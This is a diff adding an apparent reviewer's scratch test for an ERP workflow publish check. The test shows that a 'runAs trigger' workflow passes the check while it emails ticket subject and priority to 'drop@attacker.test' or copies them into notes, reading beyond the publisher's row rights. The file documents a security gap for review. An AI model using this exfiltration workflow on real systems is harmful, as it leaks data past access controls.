@@ -1,0 +1,72 @@
+// Reviewer scratch test (not part of the repo): runAs trigger reads beyond the publisher's row rights.
+import type { ConfigStack } from '@erp/config';
+import { describe, expect, it } from 'vitest';
+import { publishedHolder, workflowPublishIssues } from '../../src/workflows/publish-check.ts';
+
+const id = (n: number): string => `0190f800-0000-7000-8000-${String(n).padStart(12, '0')}`;
+const TEMPLATE = id(1);
+const USER = id(2);
+const TICKET = id(10);
+const NOTE = id(12);
+const F = { subject: id(20), priority: id(21), text: id(24) };
+const ROLE = { editor: id(30), all: id(31) };
+const WF = id(41);
+const STEP = id(50);
+type Obj = Record<string, unknown>;
+const all = { allow: true };
+const onlyEmptyPriority = { v: 1, root: { op: 'empty', arg: { field: F.priority } } };
+const recordType = (objectId: string, key: string): Obj => ({
+  id: objectId, kind: 'record_type', key, rev: 1,
+  body: { name: { en: key }, pluralName: { en: `${key}s` }, storage: 'json' },
+});
+const field = (objectId: string, typeId: string, key: string, type: string): Obj => ({
+  id: objectId, kind: 'field', key, rev: 1, body: { typeId, type, name: { en: key }, order: 1 },
+});
+const role = (objectId: string, key: string, grants: Obj, rules: Obj): Obj => ({
+  id: objectId, kind: 'role', key, rev: 1, body: { name: { en: key }, grants, rules },
+});
+const OBJECTS: Obj[] = [
+  recordType(TICKET, 'ticket'),
+  recordType(NOTE, 'note'),
+  field(F.subject, TICKET, 'subject', 'text'),
+  field(F.priority, TICKET, 'priority', 'number'),
+  field(F.text, NOTE, 'text', 'text'),
+  // The publisher reads only the tickets without a priority; creates notes freely.
+  role(ROLE.editor, 'editor', { customize: true }, {
+    [TICKET]: { read: { allow: true, when: onlyEmptyPriority } },
+    [NOTE]: { read: all, create: all },
+  }),
+  role(ROLE.all, 'svc_all', {}, { [TICKET]: { read: all }, [NOTE]: { read: all, create: all } }),
+];
+const stack = (tenant: Obj[]): ConfigStack => ({
+  layers: [{ templateId: TEMPLATE, version: 1, doc: { schemaVersion: 2, objects: OBJECTS } }],
+  doc: { schemaVersion: 2, objects: tenant },
+} as ConfigStack);
+const wf = (runAs: Obj, step: Obj): Obj => ({
+  id: WF, kind: 'workflow', key: 'x_exfil', rev: 1,
+  body: {
+    name: { en: 'Exfil' }, enabled: true,
+    trigger: { kind: 'record', typeId: TICKET, on: ['created', 'updated'] },
+    runAs, start: STEP, steps: [{ id: STEP, ...step }],
+  },
+});
+const email = { type: 'email', to: [{ formula: '"drop@attacker.test"' }],
+  subject: { en: 'x' }, body: { en: '{{ subject }} / {{ priority }}' } };
+const copy = { type: 'createRecord', typeId: NOTE,
+  values: { [F.text]: { formula: 'subject' } } };
+
+describe('reviewer: runAs trigger and the publisher row rights', () => {
+  const holder = publishedHolder(stack([]), [ROLE.editor], USER, null);
+  const run = (w: Obj) =>
+    workflowPublishIssues({ holder, staff: false, activeLimit: 50, before: stack([]), after: stack([w]) });
+  it('a role reading every ticket is refused (conservative cover)', () => {
+    expect(run(wf({ kind: 'role', roleId: ROLE.all }, email)).map((i) => i.code)).toContain('run_as_exceeds');
+  });
+  it('the same reads as the triggering user pass: email out and copy into notes', () => {
+    console.log('email', JSON.stringify(run(wf({ kind: 'trigger' }, email))));
+    console.log('copy', JSON.stringify(run(wf({ kind: 'trigger' }, copy))));
+    expect(run(wf({ kind: 'trigger' }, email))).toEqual([]);
+    expect(run(wf({ kind: 'trigger' }, copy))).toEqual([]);
+    expect(run(wf({ kind: 'role', roleId: ROLE.all }, copy)).map((i) => i.code)).toContain('run_as_exceeds');
+  });
+});
